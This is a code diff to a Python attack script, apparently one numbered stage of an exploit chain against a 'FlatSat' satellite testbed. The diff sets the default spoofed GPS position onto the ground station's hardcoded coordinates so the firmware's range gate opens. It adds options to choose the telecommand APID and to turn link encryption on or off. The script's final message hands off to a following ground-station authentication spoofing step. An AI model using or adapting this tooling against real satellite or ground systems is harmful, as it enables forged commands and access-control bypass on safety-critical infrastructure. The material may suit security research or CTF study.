@@ -26,10 +26,12 @@ GPS_OVERRIDE_APID = 0x14
 
 # Area 51 (Groom Lake) -- same default as the RF prereq. Whether it lands
 # inside the ground station's 35km range gate depends on the firmware's
-# hardcoded GS coordinates; override with --lat/--lon/--alt as needed.
-DEFAULT_LAT = 37.2431
-DEFAULT_LON = -115.7930
-DEFAULT_ALT_M = 1360.0
+# hardcoded GS coordinates (worker.cpp: 36.1699, -115.1398, Las Vegas). The
+# default below spoofs the sat ONTO the station so the range lock passes;
+# Area 51 (~130 km away) leaves the gate closed. Override with --lat/--lon.
+DEFAULT_LAT = 36.1699
+DEFAULT_LON = -115.1398
+DEFAULT_ALT_M = 620.0
 DEFAULT_SATS = 10
 
 
@@ -56,6 +58,11 @@ def main() -> None:
     parser.add_argument("--sats", type=int, default=DEFAULT_SATS,
                         help=f"fake satellite count to report (default {DEFAULT_SATS})")
     parser.add_argument("--seq", type=int, default=1, help="starting SPP sequence count")
+    parser.add_argument("--apid", type=lambda x: int(x, 0), default=GPS_OVERRIDE_APID,
+                        help="GPS_OVERRIDE TC APID (default 0x14 as shipped; use "
+                             "0x16 on the FlatSat-ISL firmware, where 0x14 is ISL_RELAY)")
+    parser.add_argument("--encrypt", choices=("on", "off"), default="on",
+                        help="encrypt to match the secure link (default on)")
     parser.add_argument("--port", default=None,
                         help="serial port for the USBRadioLink (default: autodetect)")
     parser.add_argument("--quiet", action="store_true")
@@ -70,8 +77,8 @@ def main() -> None:
 
     payload = build_gps_override_payload(args.lat, args.lon, args.alt, args.sats)
 
-    with FlatSatUSB(port=args.port, encrypt=True, verbose=not args.quiet) as fsat:
-        fsat.send_raw_tc(GPS_OVERRIDE_APID, payload, seq=args.seq, listen_seconds=1.0)
+    with FlatSatUSB(port=args.port, encrypt=(args.encrypt == "on"), verbose=not args.quiet) as fsat:
+        fsat.send_raw_tc(args.apid, payload, seq=args.seq, listen_seconds=1.0)
 
     print("[+] Sent over USB. Run 05_gs_auth_spoofing_usb.py next -- this step only "
           "sets the position, it does not touch GS_ACCESS at all.")
